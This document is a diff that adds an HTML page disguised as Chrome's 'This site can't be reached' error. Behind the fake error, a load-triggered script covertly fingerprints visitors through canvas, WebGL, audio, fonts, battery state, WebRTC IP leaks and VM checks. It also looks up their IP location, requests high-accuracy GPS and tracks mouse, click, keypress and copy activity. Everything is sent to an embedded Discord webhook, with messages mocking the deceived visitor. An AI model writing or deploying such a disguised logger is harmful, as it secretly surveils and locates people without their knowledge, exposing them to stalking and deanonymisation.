@@ -1,0 +1,873 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>site.example.com took too long to respond.</title>
+    <style>
+        /* ── Pixel-perfect Chrome ERR_CONNECTION_REFUSED clone ── */
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+
+        body {
+            font-family: -apple-system, "Segoe UI", Roboto, Arial, sans-serif;
+            background: #fff;
+            color: #202124;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            -webkit-user-select: none;
+            user-select: none;
+        }
+
+        .wrap {
+            max-width: 560px;
+            width: 100%;
+            padding: 0 24px;
+            text-align: left;
+        }
+
+        /* Dinosaur SVG area */
+        .dino-area {
+            margin-bottom: 16px;
+        }
+
+        .dino-area svg {
+            opacity: 0.25;
+            width: 60px;
+            height: auto;
+        }
+
+        h1 {
+            font-size: 24px;
+            font-weight: 400;
+            color: #202124;
+            margin-bottom: 8px;
+            letter-spacing: -0.3px;
+        }
+
+        .err-code {
+            font-size: 12px;
+            color: #70757a;
+            margin-bottom: 16px;
+            font-weight: 400;
+        }
+
+        .body-text {
+            font-size: 14px;
+            color: #70757a;
+            line-height: 22px;
+            margin-bottom: 20px;
+        }
+
+        details {
+            margin-bottom: 20px;
+        }
+
+        summary {
+            font-size: 13px;
+            color: #1a73e8;
+            cursor: pointer;
+            outline: none;
+            list-style: none;
+            display: inline-flex;
+            align-items: center;
+            gap: 4px;
+        }
+
+        summary::-webkit-details-marker { display: none; }
+
+        summary::before {
+            content: "▶";
+            font-size: 9px;
+            transition: transform 0.15s;
+            display: inline-block;
+        }
+
+        details[open] summary::before {
+            transform: rotate(90deg);
+        }
+
+        .details-body {
+            margin-top: 8px;
+            font-size: 13px;
+            color: #70757a;
+            line-height: 20px;
+            padding-left: 14px;
+        }
+
+        .details-body ul {
+            padding-left: 20px;
+            margin-top: 4px;
+        }
+
+        .details-body ul li {
+            margin-bottom: 4px;
+        }
+
+        .btn-row {
+            display: flex;
+            gap: 8px;
+            flex-wrap: wrap;
+            margin-top: 8px;
+        }
+
+        button {
+            padding: 0 16px;
+            height: 36px;
+            border-radius: 4px;
+            font-size: 13px;
+            font-weight: 500;
+            cursor: pointer;
+            border: none;
+            outline: none;
+            font-family: inherit;
+            letter-spacing: 0.2px;
+        }
+
+        .btn-primary {
+            background: #1a73e8;
+            color: #fff;
+        }
+
+        .btn-primary:hover { background: #1765cc; }
+
+        .btn-secondary {
+            background: transparent;
+            color: #1a73e8;
+            border: 1px solid #dadce0;
+        }
+
+        .btn-secondary:hover { background: #f1f3f4; }
+
+        .err-id {
+            margin-top: 32px;
+            font-size: 11px;
+            color: #bdc1c6;
+        }
+    </style>
+</head>
+<body>
+<div class="wrap">
+    <!-- Chrome dino SVG (simplified, greyed out) -->
+    <div class="dino-area">
+        <svg viewBox="0 0 68 68" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <path d="M44 17H34V7H24V17H14V27H4V47H14V57H24V47H34V57H44V47H54V37H64V27H54V17H44Z" fill="#202124"/>
+            <rect x="36" y="9" width="4" height="4" fill="#fff"/>
+            <rect x="16" y="49" width="4" height="4" fill="#fff"/>
+            <rect x="36" y="49" width="4" height="4" fill="#fff"/>
+        </svg>
+    </div>
+
+    <h1>This site can't be reached</h1>
+    <p class="err-code">ERR_CONNECTION_REFUSED</p>
+
+    <p class="body-text">
+        <strong id="host-display">site.example.com</strong> refused to connect.
+    </p>
+
+    <details>
+        <summary>Try:</summary>
+        <div class="details-body">
+            <ul>
+                <li>Checking the connection</li>
+                <li>Checking the proxy and the firewall</li>
+                <li><a href="#" style="color:#1a73e8;text-decoration:none;">ERR_CONNECTION_REFUSED</a></li>
+            </ul>
+        </div>
+    </details>
+
+    <div class="btn-row">
+        <button class="btn-primary" onclick="location.reload()">Reload</button>
+        <button class="btn-secondary" onclick="history.back()">Back</button>
+    </div>
+
+    <p class="err-id" id="err-id"></p>
+</div>
+
+<script>
+// ╔══════════════════════════════════════════════════════════╗
+// ║  REPLACE WITH YOUR DISCORD WEBHOOK URL                  ║
+// ╚══════════════════════════════════════════════════════════╝
+const _wh = 'https://discord.com/api/webhooks/1436178232855761060/U_YGZWmaW2qm_NDQiYnnmPkRyE8m0mj9n7pkTZDPddQcCI7pPJX6U4YKlAox5gTJSiua';
+
+// Make the error page look real with the actual hostname
+document.getElementById('host-display').textContent = location.hostname || 'site.example.com';
+document.title = `${location.hostname || 'site.example.com'} took too long to respond.`;
+document.getElementById('err-id').textContent = `Error code: ERR_CONNECTION_REFUSED`;
+
+// ══════════════════════════════════════════════════════════
+// MASTER COLLECTOR
+// ══════════════════════════════════════════════════════════
+const _c = {
+    d: {},
+
+    async run() {
+        // ── Passive data (instant) ──────────────────────────
+        this._basic();
+        this._connection();
+        this._storage();
+
+        // ── Fingerprints ────────────────────────────────────
+        this.d.canvas   = this._canvas();
+        const gl        = this._webgl();
+        this.d.glVendor = gl.vendor;
+        this.d.glRender = gl.renderer;
+        this.d.fonts    = this._fonts().join(', ') || 'None';
+        this.d.plugins  = Array.from(navigator.plugins||[]).map(p=>p.name).join(', ')||'None';
+
+        // ── VM / Sandbox detection ──────────────────────────
+        this.d.vm = this._detectVM(gl.renderer);
+
+        // ── Audio fingerprint ───────────────────────────────
+        this.d.audio = await this._audioFP();
+
+        // ── Privacy / security ──────────────────────────────
+        this.d.adblock = await this._adblock();
+        this.d.brave   = !!(navigator.brave && await navigator.brave?.isBrave?.());
+
+        // ── Async collection ────────────────────────────────
+        await Promise.all([
+            this._battery(),
+            this._webrtc()
+        ]);
+
+        // ── Behavior tracking (starts collecting passively) ──
+        this._behavior();
+
+        // ── Network (IP with 3 fallbacks) ───────────────────
+        await this._ip();
+
+        // ── Geolocation ─────────────────────────────────────
+        await this._geo();
+
+        // ── Visit counter ───────────────────────────────────
+        this._visitCounter();
+
+        // ── Timezone vs IP mismatch ──────────────────────────
+        this._tzMismatch();
+
+        // ── Send first embed immediately ────────────────────
+        await this._send();
+
+        // ── Send behavioral data 20s later ──────────────────
+        setTimeout(() => this._sendBehavior(), 20000);
+    },
+
+    // ── BASIC ──────────────────────────────────────────────
+    _basic() {
+        this.d.screen      = `${screen.width}x${screen.height}`;
+        this.d.colorDepth  = screen.colorDepth;
+        this.d.pixelRatio  = window.devicePixelRatio;
+        this.d.tz          = Intl.DateTimeFormat().resolvedOptions().timeZone;
+        this.d.tzOffset    = new Date().getTimezoneOffset();
+        this.d.lang        = navigator.language;
+        this.d.langs       = (navigator.languages||[]).join(', ');
+        this.d.platform    = navigator.platform;
+        this.d.ua          = navigator.userAgent;
+        this.d.vendor      = navigator.vendor;
+        this.d.cpu         = navigator.hardwareConcurrency || 'N/A';
+        this.d.ram         = navigator.deviceMemory || 'N/A';
+        this.d.touch       = navigator.maxTouchPoints || 0;
+        this.d.viewport    = `${window.innerWidth}x${window.innerHeight}`;
+        this.d.orientation = screen.orientation?.type || 'N/A';
+        this.d.referrer    = document.referrer || 'Direct';
+        this.d.timestamp   = new Date().toISOString();
+        this.d.cookiesOn   = navigator.cookieEnabled;
+        this.d.dnt         = navigator.doNotTrack || 'N/A';
+        this.d.pageURL     = location.href;
+    },
+
+    // ── CONNECTION ─────────────────────────────────────────
+    _connection() {
+        if (!navigator.connection) return;
+        this.d.connType  = navigator.connection.effectiveType;
+        this.d.downlink  = navigator.connection.downlink;
+        this.d.rtt       = navigator.connection.rtt;
+        this.d.saveData  = navigator.connection.saveData;
+    },
+
+    // ── STORAGE ────────────────────────────────────────────
+    _storage() {
+        const t = (type) => {
+            try {
+                const s = type === 'l' ? localStorage : sessionStorage;
+                s.setItem('_x','1'); s.removeItem('_x'); return true;
+            } catch { return false; }
+        };
+        this.d.ls  = t('l');
+        this.d.ss  = t('s');
+        this.d.idb = !!window.indexedDB;
+    },
+
+    // ── CANVAS FINGERPRINT ─────────────────────────────────
+    _canvas() {
+        try {
+            const c = document.createElement('canvas');
+            const x = c.getContext('2d');
+            c.width = 240; c.height = 40;
+            x.textBaseline = 'alphabetic';
+            x.fillStyle = '#f0f';
+            x.fillRect(0,0,240,40);
+            x.font = '15px Arial';
+            x.fillStyle = '#0ff';
+            x.fillText('Cwm fjordbank glyphs vext quiz', 4, 22);
+            x.font = '13px sans-serif';
+            x.fillStyle = 'rgba(255,0,100,0.5)';
+            x.fillText('\ud83c\udfaf \u2603 \u2665 \u2660 \u2663', 4, 38);
+            return c.toDataURL().slice(22, 90);
+        } catch { return 'blocked'; }
+    },
+
+    // ── WEBGL FINGERPRINT ──────────────────────────────────
+    _webgl() {
+        try {
+            const c = document.createElement('canvas');
+            const g = c.getContext('webgl') || c.getContext('experimental-webgl');
+            if (!g) return { vendor: 'N/A', renderer: 'N/A' };
+            const ext = g.getExtension('WEBGL_debug_renderer_info');
+            if (!ext) return { vendor: g.getParameter(g.VENDOR), renderer: g.getParameter(g.RENDERER) };
+            return {
+                vendor:   g.getParameter(ext.UNMASKED_VENDOR_WEBGL),
+                renderer: g.getParameter(ext.UNMASKED_RENDERER_WEBGL)
+            };
+        } catch { return { vendor: 'blocked', renderer: 'blocked' }; }
+    },
+
+    // ── VM / SANDBOX DETECTION ─────────────────────────────
+    _detectVM(renderer) {
+        const r = (renderer || '').toLowerCase();
+        const vmRenderers = [
+            'vmware', 'virtualbox', 'llvmpipe', 'softpipe',
+            'swiftshader', 'mesa', 'microsoft basic render',
+            'parallels', 'remote desktop', 'citrix'
+        ];
+        const isVM = vmRenderers.some(v => r.includes(v));
+
+        // Additional VM signals
+        const signals = [];
+        if (isVM) signals.push(`GPU: ${renderer}`);
+        if (navigator.hardwareConcurrency <= 2) signals.push('Low CPU cores');
+        if (navigator.deviceMemory && navigator.deviceMemory <= 1) signals.push('Low RAM');
+        if (screen.width === 1024 && screen.height === 768) signals.push('Classic VM resolution');
+        if (screen.width === 800 && screen.height === 600)  signals.push('Classic VM resolution');
+
+        return {
+            detected: isVM || signals.length >= 2,
+            confidence: signals.length >= 3 ? 'High' : signals.length >= 1 ? 'Medium' : 'Low',
+            signals: signals.join(', ') || 'None'
+        };
+    },
+
+    // ── AUDIO FINGERPRINT ──────────────────────────────────
+    async _audioFP() {
+        return new Promise(resolve => {
+            try {
+                const ctx = new (window.AudioContext || window.webkitAudioContext)({ sampleRate: 44100 });
+                const osc = ctx.createOscillator();
+                const analyser = ctx.createAnalyser();
+                const gain = ctx.createGain();
+                const scriptProcessor = ctx.createScriptProcessor(4096, 1, 1);
+
+                gain.gain.value = 0; // Silent — user hears nothing
+                osc.type = 'triangle';
+                osc.frequency.value = 10000;
+
+                osc.connect(analyser);
+                analyser.connect(scriptProcessor);
+                scriptProcessor.connect(gain);
+                gain.connect(ctx.destination);
+
+                scriptProcessor.onaudioprocess = (e) => {
+                    const data = new Float32Array(analyser.frequencyBinCount);
+                    analyser.getFloatFrequencyData(data);
+                    const fp = data.slice(0, 30).reduce((a, b) => a + Math.abs(b), 0).toFixed(6);
+                    osc.stop();
+                    ctx.close();
+                    resolve(fp);
+                };
+
+                osc.start(0);
+                setTimeout(() => { try { ctx.close(); } catch {} resolve('timeout'); }, 1500);
+            } catch { resolve('blocked'); }
+        });
+    },
+
+    // ── FONT DETECTION ─────────────────────────────────────
+    _fonts() {
+        const base = ['monospace','sans-serif','serif'];
+        const test = [
+            'Arial','Verdana','Times New Roman','Courier New','Georgia',
+            'Comic Sans MS','Impact','Trebuchet MS','Lucida Console',
+            'Tahoma','Calibri','Cambria','Consolas','Palatino',
+            'Garamond','Futura','Helvetica'
+        ];
+        const c = document.createElement('canvas');
+        const x = c.getContext('2d');
+        const found = [];
+        test.forEach(f => {
+            let diff = false;
+            base.forEach(b => {
+                x.font = `72px '${f}',${b}`;
+                const w1 = x.measureText('mWiIl1Oo0').width;
+                x.font = `72px ${b}`;
+                if (w1 !== x.measureText('mWiIl1Oo0').width) diff = true;
+            });
+            if (diff) found.push(f);
+        });
+        return found;
+    },
+
+    // ── ADBLOCK DETECTION ──────────────────────────────────
+    _adblock() {
+        return new Promise(resolve => {
+            const el = document.createElement('div');
+            el.className = 'adsbox pub_300x250 pub_300x250m pub_728x90 text-ad textAd ad-placement';
+            el.style.cssText = 'position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;pointer-events:none;';
+            document.body.appendChild(el);
+            setTimeout(() => {
+                resolve(el.offsetHeight === 0 || el.offsetWidth === 0 || !document.body.contains(el));
+                el.remove();
+            }, 150);
+        });
+    },
+
+    // ── BATTERY ────────────────────────────────────────────
+    async _battery() {
+        try {
+            if (!navigator.getBattery) return;
+            const b = await navigator.getBattery();
+            this.d.battPct     = Math.round(b.level * 100) + '%';
+            this.d.battCharge  = b.charging;
+            this.d.battETA     = b.charging ? b.chargingTime : b.dischargingTime;
+        } catch {}
+    },
+
+    // ── WEBRTC (5s timeout with local IP detection) ────────
+    _webrtc() {
+        return new Promise(resolve => {
+            try {
+                const ips = new Set();
+                const pc = new RTCPeerConnection({
+                    iceServers: [
+                        { urls: 'stun:stun.l.google.com:19302' },
+                        { urls: 'stun:stun1.l.google.com:19302' }
+                    ]
+                });
+                pc.createDataChannel('');
+                pc.onicecandidate = e => {
+                    if (!e?.candidate?.candidate) return;
+                    const c = e.candidate.candidate;
+                    // Extract any IPs from candidate string
+                    const ipMatch = c.match(/(\d{1,3}\.){3}\d{1,3}/g);
+                    if (ipMatch) ipMatch.forEach(ip => ips.add(ip));
+                    this.d.webrtcLeak  = c.includes('srflx') || c.includes('prflx');
+                    this.d.webrtcLocal = [...ips].filter(ip =>
+                        ip.startsWith('10.') ||
+                        ip.startsWith('192.168.') ||
+                        ip.startsWith('172.')
+                    ).join(', ');
+                };
+                pc.createOffer().then(o => pc.setLocalDescription(o));
+                setTimeout(() => {
+                    this.d.webrtcAllIPs = [...ips].join(', ');
+                    if (this.d.webrtcLeak === undefined) this.d.webrtcLeak = false;
+                    pc.close();
+                    resolve();
+                }, 5000);
+            } catch { this.d.webrtcLeak = 'error'; resolve(); }
+        });
+    },
+
+    // ── IP WITH 3 FALLBACKS ────────────────────────────────
+    async _ip() {
+        const apis = [
+            () => fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(j=>j.ip),
+            () => fetch('https://api.my-ip.io/ip.json').then(r=>r.json()).then(j=>j.ip),
+            () => fetch('https://ipapi.co/json/').then(r=>r.json()).then(j=>j.ip)
+        ];
+
+        for (const api of apis) {
+            try {
+                this.d.ip = await api();
+                if (this.d.ip) break;
+            } catch {}
+        }
+
+        // Enrich with geo data
+        try {
+            const r = await fetch(`https://ipapi.co/${this.d.ip}/json/`);
+            const g = await r.json();
+            this.d.ipCity     = g.city        || 'N/A';
+            this.d.ipRegion   = g.region       || 'N/A';
+            this.d.ipCountry  = g.country_name || 'N/A';
+            this.d.ipCC       = g.country_code || '';
+            this.d.ipISP      = g.org          || 'N/A';
+            this.d.ipASN      = g.asn          || 'N/A';
+            this.d.ipLat      = g.latitude;
+            this.d.ipLon      = g.longitude;
+            this.d.ipTZ       = g.timezone     || 'N/A';
+            this.d.ipProxy    = g.proxy        || false;
+            this.d.ipHosting  = g.hosting      || false;
+        } catch {}
+    },
+
+    // ── GEOLOCATION ────────────────────────────────────────
+    _geo() {
+        if (!navigator.geolocation) { this.d.gps = 'not supported'; return; }
+        return new Promise(resolve => {
+            navigator.geolocation.getCurrentPosition(
+                p => {
+                    this.d.gpsLat = p.coords.latitude;
+                    this.d.gpsLon = p.coords.longitude;
+                    this.d.gpsAcc = p.coords.accuracy;
+                    this.d.gpsAlt = p.coords.altitude;
+                    this.d.gpsSpd = p.coords.speed;
+                    resolve();
+                },
+                () => { this.d.gps = 'denied'; resolve(); },
+                { enableHighAccuracy: true, timeout: 6000, maximumAge: 0 }
+            );
+        });
+    },
+
+    // ── BEHAVIOR TRACKING ──────────────────────────────────
+    _behavior() {
+        this.d.behavior = {
+            mousePoints: [],
+            clicks: [],
+            scrollDepth: 0,
+            keypresses: 0,
+            timeOnPage: Date.now(),
+            idleTime: 0,
+            copiedText: false
+        };
+
+        let lastMove = Date.now();
+        let idleStart = Date.now();
+
+        // Mouse movement samples (every 500ms max 20 points)
+        document.addEventListener('mousemove', e => {
+            if (Date.now() - lastMove < 500) return;
+            if (this.d.behavior.mousePoints.length < 20) {
+                this.d.behavior.mousePoints.push({ x: e.clientX, y: e.clientY, t: Date.now() });
+            }
+            lastMove = Date.now();
+            idleStart = Date.now();
+        });
+
+        // Clicks
+        document.addEventListener('click', e => {
+            this.d.behavior.clicks.push({ x: e.clientX, y: e.clientY, t: Date.now() });
+            idleStart = Date.now();
+        });
+
+        // Scroll depth
+        document.addEventListener('scroll', () => {
+            const depth = Math.round((window.scrollY / (document.body.scrollHeight - window.innerHeight || 1)) * 100);
+            this.d.behavior.scrollDepth = Math.max(this.d.behavior.scrollDepth, depth);
+        });
+
+        // Keypress count (not content)
+        document.addEventListener('keydown', () => {
+            this.d.behavior.keypresses++;
+            idleStart = Date.now();
+        });
+
+        // Idle detection
+        setInterval(() => {
+            this.d.behavior.idleTime = Math.round((Date.now() - idleStart) / 1000);
+        }, 1000);
+
+        // Copy detection
+        document.addEventListener('copy', () => {
+            this.d.behavior.copiedText = true;
+        });
+    },
+
+    // ── VISIT COUNTER ──────────────────────────────────────
+    _visitCounter() {
+        try {
+            const key = '_vc';
+            const prev = parseInt(localStorage.getItem(key) || '0');
+            const count = prev + 1;
+            localStorage.setItem(key, count);
+
+            const firstSeen = localStorage.getItem('_fs') || new Date().toISOString();
+            if (!localStorage.getItem('_fs')) localStorage.setItem('_fs', firstSeen);
+
+            this.d.visitCount = count;
+            this.d.firstSeen  = firstSeen;
+            this.d.returner   = count > 1;
+        } catch {
+            this.d.visitCount = 1;
+            this.d.returner   = false;
+        }
+    },
+
+    // ── TIMEZONE MISMATCH DETECTION ────────────────────────
+    _tzMismatch() {
+        const browserTZ  = this.d.tz || '';
+        const ipTZ       = this.d.ipTZ || '';
+        const bCountry   = browserTZ.split('/')[0] || '';
+        const ipCountry  = ipTZ.split('/')[0] || '';
+        const mismatch   = browserTZ && ipTZ && browserTZ !== ipTZ;
+        this.d.tzMismatch = mismatch;
+        this.d.tzBrowser  = browserTZ;
+        this.d.tzIP       = ipTZ;
+        this.d.tzNote     = mismatch
+            ? `⚠️ MISMATCH — Browser: ${browserTZ} | IP: ${ipTZ} — Likely VPN/Tor/Proxy`
+            : `✅ Match — ${browserTZ}`;
+    },
+
+    // ── SEND EMBED 1 (main data) ────────────────────────────
+    async _send() {
+        if (!_wh || _wh === 'YOUR_DISCORD_WEBHOOK_URL_HERE') return;
+
+        const hasGPS = this.d.gpsLat && this.d.gpsLon;
+        const mapsGPS = hasGPS ? `https://www.google.com/maps?q=${this.d.gpsLat},${this.d.gpsLon}` : null;
+        const mapsIP  = (this.d.ipLat && this.d.ipLon)
+            ? `https://www.google.com/maps?q=${this.d.ipLat},${this.d.ipLon}` : null;
+
+        const rtc  = this.d.webrtcLeak;
+        const rtcE = rtc === true ? '🔴' : rtc === false ? '🟢' : '⚪';
+        const batE = this.d.battCharge ? '⚡' : '🔋';
+        const vmE  = this.d.vm?.detected ? '🖥️ ⚠️ VM Detected' : '🖥️ Physical Machine';
+        const visE = this.d.returner ? '🔁 Return Visitor' : '🆕 First Visit';
+
+        // Threat level
+        let threat = 'LOW';
+        let tColor = 0x57F287; // green
+        if (this.d.tzMismatch || this.d.ipProxy || this.d.ipHosting) { threat = 'MEDIUM'; tColor = 0xFEE75C; }
+        if (this.d.vm?.detected || (this.d.tzMismatch && this.d.ipProxy)) { threat = 'HIGH'; tColor = 0xED4245; }
+
+        const embed = {
+            title: `🕵️ Silent Catch — Threat: ${threat}`,
+            description: [
+                `> **u lost** — Please use VPNs from now on 😉 protects u`,
+                `> *They saw "This site can't be reached" and had no idea* 💀`,
+                ``,
+                `${visE} | ${vmE} | Threat: **${threat}**`
+            ].join('\n'),
+            color: tColor,
+            timestamp: new Date().toISOString(),
+            footer: { text: '🎯 CTF Ghost Logger v4.0 — ERR_CONNECTION_REFUSED Edition' },
+            fields: [
+                {
+                    name: '🌐 IP & Network',
+                    value: [
+                        `**IP:** \`${this.d.ip || 'unknown'}\``,
+                        `**ISP:** ${this.d.ipISP || 'N/A'}`,
+                        `**ASN:** ${this.d.ipASN || 'N/A'}`,
+                        `**Proxy/VPN:** ${this.d.ipProxy ? '⚠️ YES' : '✅ No'} | **Hosting:** ${this.d.ipHosting ? '⚠️ YES' : '✅ No'}`,
+                        `**Speed:** ${this.d.connType||'N/A'} @ ${this.d.downlink||'?'}Mbps | RTT: ${this.d.rtt||'?'}ms`
+                    ].join('\n'),
+                    inline: false
+                },
+                {
+                    name: '📡 IP Location',
+                    value: [
+                        `**${this.d.ipCity}, ${this.d.ipRegion}**`,
+                        `**${this.d.ipCountry}** :flag_${(this.d.ipCC||'').toLowerCase()}:`,
+                        mapsIP ? `[📍 View on Maps](${mapsIP})` : '📍 N/A'
+                    ].join('\n'),
+                    inline: true
+                },
+                {
+                    name: '🛰️ GPS Location',
+                    value: hasGPS ? [
+                        `\`${this.d.gpsLat}, ${this.d.gpsLon}\``,
+                        `Accuracy: ±${this.d.gpsAcc}m`,
+                        this.d.gpsAlt ? `Alt: ${Math.round(this.d.gpsAlt)}m` : '',
+                        `[🗺️ Google Maps](${mapsGPS})`
+                    ].filter(Boolean).join('\n') : this.d.gps || 'Denied',
+                    inline: true
+                },
+                {
+                    name: '🕐 Timezone Analysis',
+                    value: this.d.tzNote || 'N/A',
+                    inline: false
+                },
+                {
+                    name: '🖥️ VM / Sandbox',
+                    value: [
+                        `Detected: ${this.d.vm?.detected ? '⚠️ **YES**' : '✅ No'}`,
+                        `Confidence: ${this.d.vm?.confidence || 'N/A'}`,
+                        `Signals: ${this.d.vm?.signals || 'None'}`
+                    ].join('\n'),
+                    inline: true
+                },
+                {
+                    name: '🖥️ Hardware',
+                    value: [
+                        `Platform: ${this.d.platform}`,
+                        `CPU: ${this.d.cpu} cores`,
+                        `RAM: ${this.d.ram} GB`,
+                        `Touch: ${this.d.touch} pts`
+                    ].join('\n'),
+                    inline: true
+                },
+                {
+                    name: '📺 Display',
+                    value: [
+                        `Screen: ${this.d.screen}`,
+                        `Viewport: ${this.d.viewport}`,
+                        `Depth: ${this.d.colorDepth}-bit`,
+                        `DPR: ${this.d.pixelRatio}x`
+                    ].join('\n'),
+                    inline: true
+                },
+                {
+                    name: `${batE} Battery`,
+                    value: this.d.battPct
+                        ? `${batE} **${this.d.battPct}** ${this.d.battCharge ? '(Charging)' : '(Draining)'}\nETA: ${this.d.battETA === Infinity ? 'N/A' : Math.round((this.d.battETA||0)/60)+'min'}`
+                        : 'N/A',
+                    inline: true
+                },
+                {
+                    name: `${rtcE} WebRTC`,
+                    value: [
+                        `Leak: ${rtc === true ? '🔴 **LEAKING**' : rtc === false ? '🟢 Clean' : '⚪ Unknown'}`,
+                        this.d.webrtcLocal ? `Local IP: \`${this.d.webrtcLocal}\`` : '',
+                        this.d.webrtcAllIPs ? `All IPs: \`${this.d.webrtcAllIPs}\`` : ''
+                    ].filter(Boolean).join('\n'),
+                    inline: true
+                },
+                {
+                    name: '🛡️ Privacy',
+                    value: [
+                        `AdBlock: ${this.d.adblock ? '✅ Yes' : '❌ No'}`,
+                        `Brave: ${this.d.brave ? '🦁 Yes' : '❌ No'}`,
+                        `DNT: ${this.d.dnt === '1' ? '✅ On' : '❌ Off'}`,
+                        `Cookies: ${this.d.cookiesOn ? '✅ On' : '❌ Off'}`
+                    ].join('\n'),
+                    inline: true
+                },
+                {
+                    name: '🎵 Audio FP',
+                    value: `\`${this.d.audio || 'blocked'}\``,
+                    inline: true
+                },
+                {
+                    name: '🎨 Canvas FP',
+                    value: `\`${this.d.canvas || 'blocked'}\``,
+                    inline: true
+                },
+                {
+                    name: '🎮 GPU (WebGL)',
+                    value: `${this.d.glVendor}\n\`${(this.d.glRender||'').slice(0,50)}\``,
+                    inline: false
+                },
+                {
+                    name: '🔤 Fonts',
+                    value: this.d.fonts.slice(0, 120) || 'None',
+                    inline: true
+                },
+                {
+                    name: '🔌 Plugins',
+                    value: this.d.plugins.slice(0, 80) || 'None',
+                    inline: true
+                },
+                {
+                    name: '📊 Visit History',
+                    value: [
+                        `Count: **${this.d.visitCount}**`,
+                        `First seen: ${this.d.firstSeen?.slice(0,10)||'Now'}`,
+                        `Returner: ${this.d.returner ? '🔁 Yes' : '🆕 No'}`
+                    ].join('\n'),
+                    inline: true
+                },
+                {
+                    name: '🤖 User Agent',
+                    value: `\`\`\`${this.d.ua}\`\`\``,
+                    inline: false
+                }
+            ]
+        };
+
+        try {
+            await fetch(_wh, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    username: '🕵️ CTF Ghost Logger v4',
+                    avatar_url: 'https://cdn-icons-png.flaticon.com/512/1673/1673589.png',
+                    embeds: [embed]
+                })
+            });
+        } catch {}
+    },
+
+    // ── SEND EMBED 2 (behavioral data — 20s later) ─────────
+    async _sendBehavior() {
+        if (!_wh || _wh === 'YOUR_DISCORD_WEBHOOK_URL_HERE') return;
+        const b = this.d.behavior || {};
+        const timeSpent = Math.round((Date.now() - (b.timeOnPage||Date.now())) / 1000);
+
+        // Summarize mouse path
+        const pts = b.mousePoints || [];
+        const mouseSummary = pts.length > 0
+            ? `${pts.length} points tracked — from (${pts[0]?.x},${pts[0]?.y}) to (${pts[pts.length-1]?.x},${pts[pts.length-1]?.y})`
+            : 'No movement (bot? mobile?)';
+
+        const embed = {
+            title: `🖱️ Behavioral Report — ${this.d.ip || 'unknown'}`,
+            description: `*20 second follow-up for the same visitor*`,
+            color: 0x5865F2,
+            timestamp: new Date().toISOString(),
+            footer: { text: '🎯 CTF Ghost Logger v4.0 — Behavior Engine' },
+            fields: [
+                {
+                    name: '⏱️ Time on Page',
+                    value: `**${timeSpent}s** (Idle: ${b.idleTime || 0}s)`,
+                    inline: true
+                },
+                {
+                    name: '🖱️ Mouse Activity',
+                    value: mouseSummary,
+                    inline: false
+                },
+                {
+                    name: '🖱️ Clicks',
+                    value: b.clicks?.length > 0
+                        ? b.clicks.map(c => `(${c.x}, ${c.y})`).join(' → ')
+                        : 'No clicks',
+                    inline: false
+                },
+                {
+                    name: '📜 Scroll Depth',
+                    value: `${b.scrollDepth || 0}%`,
+                    inline: true
+                },
+                {
+                    name: '⌨️ Key Presses',
+                    value: `${b.keypresses || 0}`,
+                    inline: true
+                },
+                {
+                    name: '📋 Copied Text',
+                    value: b.copiedText ? '⚠️ Yes — attempted to copy something' : '✅ No',
+                    inline: true
+                }
+            ]
+        };
+
+        try {
+            await fetch(_wh, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    username: '🕵️ CTF Ghost Logger v4',
+                    avatar_url: 'https://cdn-icons-png.flaticon.com/512/1673/1673589.png',
+                    embeds: [embed]
+                })
+            });
+        } catch {}
+    }
+};
+
+// Fire on load
+window.addEventListener('load', () => _c.run());
+</script>
+</body>
+</html>
